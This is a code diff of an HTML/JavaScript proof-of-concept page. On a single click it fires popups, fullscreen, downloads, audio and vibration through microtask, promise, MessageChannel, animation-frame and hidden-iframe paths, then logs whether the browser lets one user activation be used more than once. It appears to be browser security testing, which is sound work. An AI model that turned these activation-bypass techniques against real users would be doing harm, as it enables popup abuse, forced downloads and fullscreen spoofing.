@@ -3,21 +3,21 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>User Activation Bypass PoC</title>
+    <title>User Activation Race PoC</title>
     <style>
         body { font-family: monospace; background: #0a0a0a; color: #0f0; padding: 16px; text-align: center; }
-        #btn { background: #1a1a1a; color: #0f0; border: 2px solid #0f0; padding: 20px 40px; font-family: monospace; font-size: 1.1em; cursor: pointer; border-radius: 6px; margin: 20px; }
+        #btn { background: #1a1a1a; color: #0f0; border: 2px solid #0f0; padding: 24px 48px; font-family: monospace; font-size: 1.2em; cursor: pointer; border-radius: 6px; margin: 24px; }
         #btn:active { background: #0f0; color: #000; }
-        #log { background: #000; border: 1px solid #333; border-radius: 4px; padding: 10px; margin: 16px auto; max-width: 700px; max-height: 500px; overflow-y: auto; font-size: 0.72em; white-space: pre-wrap; text-align: left; }
+        #log { background: #000; border: 1px solid #333; border-radius: 4px; padding: 10px; margin: 16px auto; max-width: 600px; max-height: 500px; overflow-y: auto; font-size: 0.75em; white-space: pre-wrap; text-align: left; }
         .c { color: #0ff; } .y { color: #ff0; } .r { color: #f44; } .g { color: #0f0; }
     </style>
 </head>
 <body>
 
-<h2 style="color:#0ff;">Single Click — Full Activation Race</h2>
-<p style="color:#888;font-size:0.75em;">One click fires everything simultaneously. Browser should only allow one privileged action per activation.</p>
+<h2 style="color:#0ff;">User Activation Race Condition</h2>
+<p style="color:#666;font-size:0.75em;">Single click → all privileged actions fire simultaneously via sync, microtask, promise, rAF, MessageChannel, and cross-iframe vectors.</p>
 
-<button id="btn">CLICK — Fire All</button>
+<button id="btn">CLICK — Test Activation Sync</button>
 
 <div id="log"></div>
 
@@ -25,121 +25,145 @@
 const logEl = document.getElementById('log');
 function L(m,c){const d=document.createElement('div');if(c)d.className=c;d.textContent='['+new Date().toISOString().substr(11,12)+'] '+m;logEl.appendChild(d);logEl.scrollTop=logEl.scrollHeight;}
 
-const results = {
-    popups: 0,
-    fullscreen: false,
-    downloads: 0,
-    audio: false,
-    vibration: false,
-    iframePopup: false,
-    microtaskPopup: 0,
-    forwardedPopup: false
-};
+document.getElementById('btn').addEventListener('click', () => {
+    L('═══ SINGLE CLICK FIRED ═══','c');
+    const r = { popup:0, fs:false, dl:0, audio:false, vib:false, mt:0, mc:0, raf:0, iframe:false };
+    const wins = [];
 
-const popupWins = [];
+    // ── Layer 1: Sync ──
+    // fullscreen + popup + download in same call stack
+    document.documentElement.requestFullscreen()
+        .then(() => { r.fs = true; L('Fullscreen: ENTERED','y'); })
+        .catch(() => L('Fullscreen: blocked','g'));
 
-function fireAll() {
-    L('═══ SINGLE CLICK — FIRING ALL ═══', 'c');
-    const t0 = performance.now();
-
-    // --- 1. Sync popups x3 ---
     for (let i = 0; i < 3; i++) {
-        const w = window.open('about:blank','_blank','width=80,height=80,left='+(i*90));
-        if (w) { results.popups++; popupWins.push(w); }
+        const w = window.open('about:blank','_blank','width=80,height=80,left='+(i*100));
+        if (w) { r.popup++; wins.push(w); }
     }
 
-    // --- 2. Fullscreen ---
-    document.documentElement.requestFullscreen()
-        .then(() => { results.fullscreen = true; })
-        .catch(() => {});
-
-    // --- 3. Downloads x3 ---
     for (let i = 0; i < 3; i++) {
         const a = document.createElement('a');
-        a.href = URL.createObjectURL(new Blob(['test-'+i],{type:'text/plain'}));
-        a.download = 'dl-'+i+'.txt';
+        a.href = URL.createObjectURL(new Blob(['race-'+i],{type:'application/octet-stream'}));
+        a.download = 'race-'+i+'.txt';
+        document.body.appendChild(a);
         a.click();
-        results.downloads++;
+        a.remove();
+        r.dl++;
     }
 
-    // --- 4. Audio ---
     const audio = new Audio('data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=');
-    audio.play().then(() => { results.audio = true; }).catch(() => {});
+    audio.play().then(() => { r.audio = true; }).catch(() => {});
 
-    // --- 5. Vibration ---
-    if (navigator.vibrate) results.vibration = navigator.vibrate([200,100,200]);
+    if (navigator.vibrate) r.vib = navigator.vibrate([300,100,300]);
 
-    // --- 6. Microtask chain popups ---
-    let mtTried = 0;
-    function mtPopup() {
-        mtTried++;
+    // ── Layer 2: Microtask queue ──
+    queueMicrotask(() => {
         const w = window.open('about:blank','_blank','width=60,height=60');
-        if (w) { results.microtaskPopup++; popupWins.push(w); }
-        if (mtTried < 3) queueMicrotask(mtPopup);
-    }
-    queueMicrotask(mtPopup);
-
-    // --- 7. Promise.resolve popup ---
-    Promise.resolve().then(() => {
-        const w = window.open('about:blank','_blank','width=60,height=60');
-        if (w) { results.popups++; popupWins.push(w); }
+        if (w) { r.mt++; wins.push(w); }
+        queueMicrotask(() => {
+            const w2 = window.open('about:blank','_blank','width=60,height=60');
+            if (w2) { r.mt++; wins.push(w2); }
+            queueMicrotask(() => {
+                const a = document.createElement('a');
+                a.href = URL.createObjectURL(new Blob(['mt-dl'],{type:'application/octet-stream'}));
+                a.download = 'microtask-dl.txt';
+                a.click();
+                r.dl++;
+            });
+        });
     });
 
-    // --- 8. Iframe forwarded activation ---
+    // ── Layer 3: Promise chain ──
+    Promise.resolve().then(() => {
+        const w = window.open('about:blank','_blank','width=60,height=60');
+        if (w) { r.popup++; wins.push(w); }
+        return Promise.resolve();
+    }).then(() => {
+        const w = window.open('about:blank','_blank','width=60,height=60');
+        if (w) { r.popup++; wins.push(w); }
+    });
+
+    // ── Layer 4: MessageChannel (different task priority) ──
+    const ch = new MessageChannel();
+    ch.port1.onmessage = () => {
+        const w = window.open('about:blank','_blank','width=60,height=60');
+        if (w) { r.mc++; wins.push(w); }
+        // second attempt
+        const ch2 = new MessageChannel();
+        ch2.port1.onmessage = () => {
+            const w2 = window.open('about:blank','_blank','width=60,height=60');
+            if (w2) { r.mc++; wins.push(w2); }
+        };
+        ch2.port2.postMessage(0);
+    };
+    ch.port2.postMessage(0);
+
+    // ── Layer 5: requestAnimationFrame ──
+    requestAnimationFrame(() => {
+        const w = window.open('about:blank','_blank','width=60,height=60');
+        if (w) { r.raf++; wins.push(w); }
+        const a = document.createElement('a');
+        a.href = URL.createObjectURL(new Blob(['raf-dl'],{type:'application/octet-stream'}));
+        a.download = 'raf-dl.txt';
+        a.click();
+        r.dl++;
+    });
+
+    // ── Layer 6: Cross-iframe activation forward ──
     const f = document.createElement('iframe');
-    f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;';
+    f.style.cssText = 'width:0;height:0;border:0;position:fixed;';
     f.srcdoc = `<script>
         window.addEventListener('message',function(e){
             if(e.data!=='go')return;
             var w=window.open('about:blank');
-            parent.postMessage(w?'iframe-yes':'iframe-no','*');
-            if(w)setTimeout(function(){w.close()},2000);
+            parent.postMessage(w?'if-yes':'if-no','*');
+            if(w)setTimeout(function(){w.close()},3000);
         });
     <\/script>`;
     document.body.appendChild(f);
     f.onload = () => f.contentWindow.postMessage('go','*');
 
     window.addEventListener('message', function h(e) {
-        if (e.data === 'iframe-yes') { results.iframePopup = true; window.removeEventListener('message',h); }
-        if (e.data === 'iframe-no') { results.iframePopup = false; window.removeEventListener('message',h); }
+        if (e.data === 'if-yes') { r.iframe = true; window.removeEventListener('message',h); }
+        if (e.data === 'if-no') { r.iframe = false; window.removeEventListener('message',h); }
     });
 
-    // --- Report after everything settles ---
+    // ── Report ──
     setTimeout(() => {
-        const dt = (performance.now() - t0).toFixed(1);
-        L('', '');
-        L('═══ RESULTS (' + dt + 'ms) ═══', 'c');
-        report('Sync popups', results.popups + '/3', results.popups > 1);
-        report('Microtask popups', results.microtaskPopup + '/3', results.microtaskPopup > 0);
-        report('Promise popup', results.popups > 3 ? 'YES' : 'NO', results.popups > 3);
-        report('Fullscreen', results.fullscreen ? 'YES' : 'NO', results.fullscreen && results.popups > 0);
-        report('Downloads triggered', results.downloads + '/3', results.downloads > 1);
-        report('Audio autoplay', results.audio ? 'YES' : 'NO', results.audio && results.popups > 0);
-        report('Vibration', results.vibration ? 'YES' : 'NO', results.vibration);
-        report('Iframe forwarded popup', results.iframePopup ? 'YES' : 'NO', results.iframePopup);
+        L('','');
+        L('═══ RESULTS ═══','c');
+        L('Sync popups:         ' + r.popup, r.popup > 1 ? 'r' : 'g');
+        L('Microtask popups:    ' + r.mt, r.mt > 0 ? 'r' : 'g');
+        L('MessageChannel pops: ' + r.mc, r.mc > 0 ? 'r' : 'g');
+        L('rAF popup:           ' + r.raf, r.raf > 0 ? 'r' : 'g');
+        L('Iframe fwd popup:    ' + (r.iframe ? 'YES' : 'NO'), r.iframe ? 'r' : 'g');
+        L('Fullscreen:          ' + (r.fs ? 'YES' : 'NO'), r.fs ? 'y' : 'g');
+        L('Downloads triggered: ' + r.dl, r.dl > 1 ? 'y' : 'g');
+        L('Audio autoplay:      ' + (r.audio ? 'YES' : 'NO'), r.audio ? 'y' : 'g');
+        L('Vibration:           ' + (r.vib ? 'YES' : 'NO'), r.vib ? 'y' : 'g');
 
-        const total = results.popups + results.microtaskPopup + (results.fullscreen?1:0) + (results.audio?1:0) + (results.iframePopup?1:0);
-        L('', '');
-        L('Total privileged actions from 1 click: ' + total, total > 2 ? 'r' : 'g');
-        if (total > 2) L('⚠ USER ACTIVATION CONSUMED MULTIPLE TIMES', 'r');
-        else L('✓ Activation properly rate-limited.', 'g');
+        const totalPop = r.popup + r.mt + r.mc + r.raf + (r.iframe?1:0);
+        const totalAll = totalPop + (r.fs?1:0) + (r.audio?1:0);
+        L('','');
+        L('Total popups:             ' + totalPop, totalPop > 1 ? 'r' : 'g');
+        L('Total privileged actions:  ' + totalAll, totalAll > 2 ? 'r' : 'g');
+
+        if (totalPop > 1) L('⚠ ACTIVATION RACE — multiple popups from 1 click!','r');
+        if (r.fs && totalPop > 0) L('⚠ Fullscreen + popup(s) from same activation!','r');
+        if (r.audio && totalPop > 0) L('⚠ Audio played after activation consumed by popup!','r');
+        if (r.mc > 0) L('⚠ MessageChannel bypassed activation consumption!','r');
+        if (r.iframe) L('⚠ Activation forwarded to child iframe!','r');
+        if (totalAll <= 2) L('✓ Browser properly rate-limited activation.','g');
 
         // cleanup
         if (document.fullscreenElement) document.exitFullscreen();
-        setTimeout(() => { popupWins.forEach(w=>{try{w.close()}catch(e){}}); }, 1000);
-        setTimeout(() => { try{f.remove()}catch(e){} }, 2000);
-    }, 2500);
-}
+        setTimeout(() => { wins.forEach(w=>{try{w.close()}catch(e){}}); },1000);
+        setTimeout(() => { try{f.remove()}catch(e){} },2000);
+    }, 3000);
+});
 
-function report(label, value, isBad) {
-    const pad = label + ':' + ' '.repeat(Math.max(1, 28 - label.length));
-    L(pad + value, isBad ? 'r' : 'g');
-}
-
-document.getElementById('btn').addEventListener('click', fireAll);
-
-L('Ready. One click tests all activation bypass vectors.', 'y');
-L('UA: ' + navigator.userAgent, 'c');
+L('Ready. Click the button once.','y');
+L('UA: '+navigator.userAgent,'c');
 </script>
 </body>
 </html>
